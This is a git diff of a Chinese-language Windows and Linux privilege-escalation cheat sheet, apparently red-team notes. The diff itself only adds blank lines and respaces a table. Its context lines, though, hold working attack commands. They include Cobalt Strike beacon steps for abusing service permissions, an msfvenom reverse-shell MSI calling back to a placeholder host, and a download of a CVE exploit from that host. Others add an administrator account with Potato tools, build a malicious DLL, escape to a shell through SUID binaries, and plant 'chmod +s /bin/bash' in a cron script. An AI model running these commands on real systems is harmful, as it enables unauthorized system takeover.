@@ -53,6 +53,7 @@ Invoke-AllChecks
 2. 路径中某个父目录可写
 
 **示例**:
+
 ```
 路径: C:\Program Files\Vulnerable Services\Service 1.exe
 Windows按顺序尝试:
@@ -63,6 +64,7 @@ Windows按顺序尝试:
 ```
 
 **检测和利用**:
+
 ```powershell
 # 检测
 beacon> powershell Get-WmiObject win32_service | select name, pathname
@@ -89,6 +91,7 @@ beacon> connect localhost 4444
 **条件**: 标准用户对服务拥有 ChangeConfig 权限。
 
 **检测**:
+
 ```powershell
 # SharpUp枚举
 beacon> execute-assembly SharpUp.exe audit ModifiableServices
@@ -103,6 +106,7 @@ beacon> powershell Get-ServicePermission -Name VulnService2
 ```
 
 **利用**:
+
 ```
 beacon> run sc qc VulnService2                          # 查看当前配置
 beacon> mkdir C:\Temp
@@ -115,6 +119,7 @@ beacon> connect localhost 4444
 ```
 
 **恢复**:
+
 ```
 beacon> run sc config VulnService2 binPath= "\"C:\Program Files\Vulnerable Services\Service 2.exe\""
 ```
@@ -126,12 +131,14 @@ beacon> run sc config VulnService2 binPath= "\"C:\Program Files\Vulnerable Servi
 **条件**: 标准用户对服务二进制文件有Modify权限。
 
 **检测**:
+
 ```powershell
 beacon> powershell Get-Acl -Path "C:\Program Files\Vulnerable Services\Service 3.exe" | fl
 # 检查 BUILTIN\Users 是否有 Modify 权限
 ```
 
 **利用**:
+
 ```
 beacon> download "Service 3.exe"                        # 备份原始文件
 beacon> run sc stop VulnService3                        # 停止服务
@@ -143,6 +150,7 @@ beacon> connect localhost 4444
 ### 2.3 AlwaysInstallElevated
 
 **检查**:
+
 ```cmd
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
@@ -151,6 +159,7 @@ reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 **如果两个都为 0x1**: MSI安装包将以SYSTEM权限运行。
 
 **利用**:
+
 ```bash
 # 生成MSI payload
 msfvenom -p windows/x64/shell_reverse_tcp LHOST={source_ip} LPORT=8085 -f msi -o getAdmin.msi
@@ -164,12 +173,14 @@ msiexec /quiet /i C:\programdata\getAdmin.msi
 #### 2.4.1 SeImpersonatePrivilege
 
 **检查**:
+
 ```cmd
 whoami /priv
 # 查找 SeImpersonatePrivilege
 ```
 
 **利用 (SigmaPotato / 各类Potato)**:
+
 ```cmd
 # 添加管理员用户
 .\SigmaPotato.exe "net user john password123! /add"
@@ -255,6 +266,7 @@ sc.exe start dns
 - **Low**: 受限 (如IE保护模式)
 
 **Cobalt Strike内置UAC绕过**:
+
 ```
 beacon> elevate uac-token-duplication <listener>
 beacon> elevate svc-exe <listener>
@@ -289,6 +301,7 @@ iwr -uri http://{source_ip}/Windows/cve/CVE-2023-29360.exe -Outfile CVE-2023-293
 **场景**: 应用启动失败，缺少特定DLL。
 
 **检测**:
+
 ```powershell
 # 查看已安装程序
 Get-ItemProperty "HKLM:\SOFTWARE\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*" | select displayname
@@ -298,6 +311,7 @@ Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*" |
 ```
 
 **利用**:
+
 ```bash
 # 编译恶意DLL
 x86_64-w64-mingw32-gcc TextShaping.cpp --shared -o TextShaping.dll
@@ -359,7 +373,7 @@ schtasks /query /fo LIST /v
 ### 3.3 常用利用工具
 
 | 工具 | 用途 |
-| ------|------|
+| ------ | ------ |
 | `winPEAS.exe` | 全面自动化枚举 |
 | `SharpUp.exe` | C# 提权检查 |
 | `PowerUp.ps1` | PowerShell 提权套件 |
@@ -481,6 +495,7 @@ find / -perm -u=s -type f 2>/dev/null
 ```
 
 **SUID利用示例**:
+
 ```bash
 # find
 find . -exec /bin/sh -p \; -quit
@@ -520,6 +535,7 @@ timeout 5m ./pspy64
 ```
 
 **滥用可写cron脚本**:
+
 ```bash
 # 如果cron执行了可写脚本
 echo "chmod +s /bin/bash" >> /path/to/cron-script.sh
@@ -584,6 +600,7 @@ tar -zxvf exploit.tar.gz
 ```
 
 **特定CVE检测**:
+
 ```bash
 # CVE-2023-4911 (glibc < 2.35)
 ldd --version
